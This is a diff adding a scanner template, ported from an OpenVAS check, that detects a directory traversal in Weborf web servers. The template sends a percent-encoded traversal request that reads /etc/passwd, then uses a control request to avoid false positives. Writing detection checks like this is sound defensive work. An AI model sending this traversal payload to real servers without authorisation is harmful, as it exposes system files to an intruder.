@@ -1,0 +1,138 @@
+# Weborf <= 0.12.2 — directory traversal through percent-encoded slashes.
+#
+# Weborf decodes %2f in the request path after the document-root check, so
+# /..%2f..%2f..%2fetc%2fpasswd returns any file the server account can read.
+#
+# Detection (benign, read-only): the server must announce itself as Weborf,
+# then GET the traversal URL and match the uid-0 line of /etc/passwd. QoD 75.
+# tcp_connect with a verbatim request line (an HTTP client would normalise
+# the encoded segments).
+#
+# Improvements over the source NASL:
+#   - The Server header must announce Weborf (the source relies on a prior
+#     detection), so the finding is not attributed to any traversable server.
+#   - A control request (same URL, the etc directory replaced by a random absent
+#     one) must come back WITHOUT file content, so a blanket responder or a
+#     honeypot is not reported (fail-closed: no control reply, no finding).
+#   - No file content is put in the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_weborf_43016.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.100788, GPL-2.0-only).
+uid: 4cc98365-2cb7-4801-b26c-bb1362a154bf
+name: "Weborf encoded directory traversal file disclosure"
+description: |
+  Tests a Weborf web server for the directory traversal that lets a client
+  read files outside the document root. The feed first checks that the Server header
+  announces Weborf, then sends a raw GET request for eight
+  percent-encoded slash traversal segments followed by etc/passwd. The root
+  entry of /etc/passwd in a 200 reply confirms that files outside the document
+  root can be read. A control request with an absent random directory in
+  place of etc must not return file content, so a server that answers every
+  request with the same content is not reported. Only /etc/passwd is read and
+  no file content is included in the evidence.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [weborf, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/43016"
+  # OpenVAS/Greenbone NASL 2010/gb_weborf_42340.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-path
+    action: set_var
+    var_name: trav_path
+    var_value: "/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd"
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {connected: false, banner: ""}
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: init-server
+    action: set_var
+    var_name: is_play
+    var_value: false
+
+  - id: banner
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      type_of(front.banner) == "string" && egrep("(?mi)^Server:[ \\t]*Weborf", front.banner) != ""
+    store_as: is_play
+
+  - id: read-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "is_play"
+    store_as: probe
+
+  - id: content
+    action: script
+    code: |
+      type_of(probe.banner) == "string" && ereg("^HTTP/1\\.[01] 200", probe.banner) && egrep("(?m)^root:[^:\\r\\n]*:0:[01]:", probe.banner) != ""
+    condition: "is_play"
+    store_as: hit
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fnoctis-{{oob_token}}%2fetc%2fpasswd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "hit"
+    store_as: ctrl
+
+  - id: control-content
+    action: script
+    code: |
+      type_of(ctrl.banner) != "string" || egrep("(?m)^[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:", ctrl.banner) != ""
+    condition: "hit"
+    store_as: ctrl_hit
+
+  # source is the request path (trav_path), never the reply: the file content must not become evidence.
+  - id: report
+    action: match
+    source: trav_path
+    pattern: "etc%2fpasswd$"
+    condition: "hit && ctrl.connected && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Weborf encoded directory traversal file disclosure"
+        description: "The Weborf web server decoded percent-encoded slashes after checking the path: a request climbing out of the document root returned the root entry of /etc/passwd, while the same request for an absent directory returned no file content. Any other file the server account can read can be retrieved the same way."
+        remediation: "Upgrade Weborf to a release that rejects traversal in decoded request paths."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET with encoded traversal segments returned the root entry of /etc/passwd; control for an absent directory returned no file content"
+      stop: true
